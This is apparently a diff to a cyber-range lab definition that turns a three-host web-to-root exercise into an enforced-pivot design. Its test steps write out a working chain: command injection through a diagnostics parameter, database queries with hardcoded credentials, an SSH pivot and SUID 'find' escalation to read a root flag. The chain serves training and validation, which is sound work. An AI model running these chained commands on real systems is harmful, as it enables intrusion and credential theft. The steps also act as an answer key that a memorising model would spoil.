@@ -7,10 +7,10 @@ prerequisites:
 # By completion students will be able to:
 learning_outcomes:
   - Enumerate the web application and discover hidden administrative endpoints
-  - Identify and exploit a SQL injection vulnerability to bypass authentication
-  - Extract database credentials from the authenticated dashboard
-  - Connect to the backend MySQL database and retrieve assessment tokens
-  - Discover SSH credentials stored in the database
+  - Identify and exploit SQL injection to bypass authentication and extract credentials from the dashboard
+  - Obtain command execution on the application server and reach the backend database from that tier
+  - Recover SSH credentials, pivot to the processing server, and escalate through SUID abuse
+  - Chain exploitation across three systems to demonstrate full compromise
 mapped_skills:
   - web_api
 assessment_criteria:
@@ -28,9 +28,15 @@ competency_tags:
   - "web.api"
   - "web.fundamentals"
 defensive_skills:
-  - "encode_input_at_the_server"
+  - "use_parameterized_queries"
   - "enforce_authorization_on_every_object"
   - "monitor_unusual_request_patterns"
+  - "remove_diagnostic_tools_from_production"
+  - "grant_database_accounts_least_privilege"
+  - "rotate_credentials_and_use_secret_management"
+  - "audit_suid_binaries_periodically"
+  - "apply_cis_linux_hardening"
+  - "enable_file_integrity_monitoring"
 evidence_required:
   - "flag"
   - "request_and_response"
@@ -42,6 +48,9 @@ report_questions:
   - "What does the evidence not prove?"
   - "Which control would have prevented or detected the issue?"
   - "What would you record before escalating?"
+  - "Why did the application-tier foothold matter? What could the host reach that your workstation could not?"
+  - "Which database account was over-privileged, and what would least privilege have limited?"
+  - "What evidence shows the SUID binary was the privilege-escalation path?"
 
 mitre_attack:
   - tactic: Privilege Escalation
@@ -50,9 +59,9 @@ mitre_attack:
     detection: Correlate exploit attempts with privilege changes and EDR alerts.
 
 owner: "OpenCyberRange Curriculum"
-content_version: "2.5.3"
-reviewed_at: "2026-11-08"
-review_status: "automated static proof; live walkthrough pending"
+content_version: "2.6.0"
+reviewed_at: "2026-12-07"
+review_status: "content revised for enforced topology; live walkthrough pending"
 description: "MedCore Health Systems runs a clinical data platform with a hidden admin portal, a backend database, and an internal processing server. Chain together directory enumeration, SQL injection, database pivoting, lateral movement, and privilege escalation to prove full compromise across all three systems."
 
 randomize_ip_offsets: true
@@ -99,30 +108,35 @@ credentials:
 hints:
   - text: |
       Start with the web server. Check for common files that reveal hidden
-      paths. robots.txt is always worth checking. Then use gobuster with
-      /usr/share/wordlists/dirb/common.txt to confirm and discover additional
-      endpoints. One of the hidden paths leads to an administrative login form.
+      paths. robots.txt is always worth checking. Then confirm what you find
+      with directory enumeration against /usr/share/wordlists/dirb/common.txt.
+      One of the hidden paths leads to an administrative login form.
     unlock_after_minutes: 30
   - text: |
-      The admin portal login form is vulnerable to SQL injection in the
-      username field. The application uses string concatenation to build its
-      query and only checks whether the query returned a row. The query selects
-      five columns: id, username, password, email, and role. A simple
-      ' OR 1=1-- - may work, or use a UNION-based injection to fabricate a
-      row. The password field can be anything.
+      The admin portal builds its login query by concatenating the submitted
+      username and password, and it only checks whether the query returned a
+      row. Decide what that means for the password check, and how many columns
+      the query selects before you try to fabricate a row.
     unlock_after_minutes: 45
   - text: |
-      Use a UNION injection in the username field and match the five columns the
-      query selects. The dashboard shows token 1 and the database credentials.
-      Query the audit token table for token 2, then use the SSH details for the
-      internal host and enumerate for the privilege-escalation path.
-    unlock_after_minutes: 70
+      After you reach the dashboard, read the configuration panel rather than
+      only the status table. It exposes credentials and names an internal
+      support tool. That tool runs on the application host, which can reach
+      hosts your workstation cannot.
+    unlock_after_minutes: 60
+  - text: |
+      Use the support tool to run commands from the application tier. Query the
+      audit token table and the system configuration table with the database
+      account you recovered, then use the stored SSH credential to reach the
+      processing server. On that host, audit which installed binaries run with
+      elevated privileges before you look for the root-owned marker.
+    unlock_after_minutes: 75
 
-difficulty_evidence: "Static student-tester walkthrough of the workbook and lab definition; live lab run not recorded; declared difficulty 'advanced' retained as provisional."
-difficulty_evidence_source: "reviewer_walkthrough"
+difficulty_evidence: "Structural conversion to enforced tiers and pivoted test steps; the automated manifest now exercises the app-tier foothold, database read, SSH pivot, and SUID path. Live learner walkthrough not recorded; declared difficulty 'advanced' retained as provisional."
+difficulty_evidence_source: "validator_and_static_walkthrough"
 difficulty_evidence_sample: 1
 difficulty_evidence_quality: "provisional"
-difficulty_evidence_reviewed_at: "2026-11-08"
+difficulty_evidence_reviewed_at: "2026-12-07"
 workbook: "wiki/range/webpt/CH_WEB03_Advanced_Exploitation/03_Full_Web_To_Root/"
 
 topology:
@@ -138,6 +152,8 @@ topology:
     - id: "dbserver"
       label: "Database Server"
       type: "database"
+      # Kept for the topology diagram even though the service is off the
+      # student bridge; the compose label is the runtime authority.
       ip_offset: "39"
       ports: [3306]
       services: ["MySQL 8.0"]
@@ -156,26 +172,21 @@ topology:
       to: "webapp"
       label: "HTTP:80"
       access: "direct"
-    - from: "attacker"
-      to: "dbserver"
-      label: "MySQL:3306"
-      access: "direct"
-    - from: "attacker"
-      to: "internal"
-      label: "SSH:22"
-      access: "direct"
     - from: "webapp"
       to: "dbserver"
       label: "MySQL:3306"
       access: "internal"
-    - from: "dbserver"
+    - from: "webapp"
       to: "internal"
       label: "SSH:22"
       access: "internal"
 
 troubleshooting: "If the target is unreachable, confirm the lab is running and use the hostname shown in the exercise. If a command returns an unexpected error, check the port, path, and credentials before assuming the technique failed. Report a persistent technical failure to the instructor so it is not mistaken for learning difficulty."
-defensive_takeaways: "Layer the controls: patch the stack, run each service with least privilege, segment the network, restrict egress, remove unnecessary build tools and credentials from production, and monitor for post-exploitation activity. A single web flaw must not become host root."
+defensive_takeaways: "Web: use parameterized queries, remove diagnostic and support tooling from production, and monitor unusual request patterns. Database: grant application accounts least privilege, rotate credentials, and keep secrets out of application configuration screens. Linux: audit SUID binaries on a schedule, apply CIS hardening, and enable file integrity monitoring. A single web flaw must not become host root."
 test:
+  expected_services:
+  - port: 80
+    protocol: tcp
   steps:
     - name: "Web application responds on port 80"
       command: "curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}/"
@@ -194,26 +205,47 @@ test:
       command: "curl -s -b /tmp/mdc-jar http://{target.webapp}/admin-portal/dashboard 2>&1 | grep -o '1nj3ct'"
       expect: "1nj3ct"
 
-    - name: "MySQL query extracts second token from audit_tokens table"
-      command: "mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' medcore -N -e 'SELECT value FROM audit_tokens WHERE name=\"assessment\"' 2>&1"
+    - name: "Support tool executes commands on the application host"
+      command: >-
+        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; id'
+        http://{target.webapp}/admin-portal/diagnostics 2>&1
+      expect: "www-data"
+      timeout: 20
+
+    - name: "Application tier reaches the database and reads token 2"
+      command: >-
+        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.audit_tokens WHERE name=\"assessment\""'
+        http://{target.webapp}/admin-portal/diagnostics 2>&1
       expect: "d4t4b4s3"
-      timeout: 20
+      timeout: 30
 
-    - name: "SSH credentials discoverable in database system_config table"
-      command: "mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' medcore -N -e 'SELECT value FROM system_config WHERE key_name=\"PROC_SSH_PASS\"' 2>&1"
+    - name: "SSH credentials are readable from the database"
+      command: >-
+        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.system_config WHERE key_name=\"PROC_SSH_PASS\""'
+        http://{target.webapp}/admin-portal/diagnostics 2>&1
       expect: "Pr0c_SSH_2025#"
-      timeout: 20
+      timeout: 30
 
-    - name: "Pivot to internal server and read token 3"
-      command: "sshpass -p 'Pr0c_SSH_2025#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@{target.internal} 'cat /home/svcproc/marker.txt' 2>&1"
+    - name: "Pivot from the application tier to the processing server"
+      command: >-
+        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "cat /home/svcproc/marker.txt"'
+        http://{target.webapp}/admin-portal/diagnostics 2>&1
       expect: "p1v0t"
-      timeout: 15
+      timeout: 30
 
-    - name: "Escalate privileges via SUID find and read token 4"
-      command: "sshpass -p 'Pr0c_SSH_2025#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@{target.internal} 'find . -exec cat /root/flag.txt \\; -quit' 2>&1"
+    - name: "Escalate via SUID find and read token 4"
+      command: >-
+        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "find . -exec cat /root/flag.txt \; -quit"'
+        http://{target.webapp}/admin-portal/diagnostics 2>&1
       expect: "r00t3d"
-      timeout: 15
+      timeout: 30
 
-    - name: "Verify complete flag"
-      command: "echo 'OCR{1nj3ct_d4t4b4s3_p1v0t_r00t3d}'"
+    - name: "Assemble the assessment flag from the four live markers"
+      command: >-
+        t1=$(curl -s -b /tmp/mdc-jar http://{target.webapp}/admin-portal/dashboard | grep -o '1nj3ct' | head -1);
+        t2=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.audit_tokens WHERE name=\"assessment\""' http://{target.webapp}/admin-portal/diagnostics | grep -o 'd4t4b4s3' | head -1);
+        t3=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "cat /home/svcproc/marker.txt"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'p1v0t' | head -1);
+        t4=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "find . -exec cat /root/flag.txt \; -quit"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'r00t3d' | head -1);
+        printf 'OCR{%s_%s_%s_%s}\n' "$t1" "$t2" "$t3" "$t4"
       expect: "OCR{1nj3ct_d4t4b4s3_p1v0t_r00t3d}"
+      timeout: 60
